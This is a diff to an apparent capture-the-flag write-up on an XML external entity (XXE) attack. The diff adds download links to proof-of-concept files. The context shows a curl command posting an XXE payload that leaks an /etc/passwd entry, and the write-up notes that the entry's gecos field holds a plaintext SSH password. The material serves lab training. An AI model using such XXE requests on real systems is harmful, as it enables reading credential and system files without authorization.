@@ -27,6 +27,8 @@ The import route parses the XML with libxml entity resolution. Network entities 
 </note>
 ```
 
+<strong>Download:</strong> [vim_driver.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/ulfrnotes/vim_driver.py)
+
 We log in, keep the session cookie, and post the document.
 
 ```bash
@@ -34,6 +36,8 @@ $ curl -s -X POST http://target:PORT/notes -b cookie.txt \
   -H "Content-Type: application/xml" --data @xxe.xml
 ... TL:x:1000:1000:n3sTc0n83k)m,...
 ```
+
+<strong>Download:</strong> [xxe.xml](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/ulfrnotes/xxe.xml)
 
 TL's gecos field is the SSH password. That is not a hash. It is the password itself: `n3sTc0n83k)m`.
 
